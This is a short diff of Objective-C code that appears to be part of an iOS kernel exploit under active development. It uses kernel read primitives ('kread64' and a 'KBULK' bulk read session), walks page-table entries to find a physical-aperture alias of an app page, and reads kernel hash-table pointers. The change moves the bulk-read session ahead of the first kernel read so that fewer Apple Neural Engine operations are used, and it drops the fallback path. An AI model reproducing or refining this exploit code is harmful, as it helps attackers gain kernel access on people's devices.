@@ -4968,6 +4968,24 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             uint64_t *marker = (uint64_t *)((uint8_t *)page + 0x300);
             *marker = originalMarker;
 
+            // Begin KBULK BEFORE the first kernel read.  This avoids the
+            // 22-write64_max overhead of a kread64 call, keeping total ANE
+            // operations under ~30 (vs ~71 with the kread64 path in v40).
+            {
+                NSError *bulkErr = nil;
+                if ([self beginBulkReadSessionWithError:&bulkErr]) {
+                    bulkActive = YES;
+                    [self emit:@"KBULK_CARRIER bulk read session active (pre-read)"];
+                } else {
+                    [self emit:[NSString stringWithFormat:
+                        @"KBULK_CARRIER begin failed: %@",
+                        bulkErr.localizedDescription ?: @"unknown"]];
+                    failure = [NSString stringWithFormat:
+                        @"KBULK session required but failed: %@",
+                        bulkErr.localizedDescription ?: @"unknown"];
+                    break;
+                }
+            }
             // The app chooses one locked 16 KiB page. The kernel owns its
             // page table. Walk three entries and accept a physical-aperture
             // alias only if the app's marker reads back from that address.
@@ -5003,20 +5021,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                     IsSocketPreflightPointer(hashTable),
                     hashTable & 7];
                 break;
-            }
-            // Switch to KBULK for all remaining reads.  kread64 costs
-            // ~15 ANE ops per read; each KBULK retarget costs ~2 via
-            // host_statistics.  This keeps the total ANE budget under ~70.
-            {
-                NSError *bulkErr = nil;
-                if ([self beginBulkReadSessionWithError:&bulkErr]) {
-                    bulkActive = YES;
-                    [self emit:@"KBULK_CARRIER bulk read session active"];
-                } else {
-                    [self emit:[NSString stringWithFormat:
-                        @"KBULK_CARRIER fallback to kread64: %@",
-                        bulkErr.localizedDescription ?: @"unknown"]];
-                }
             }
             uint64_t rawLink = 0;
             if (!readWord(hashTable + index * 8, &rawLink,
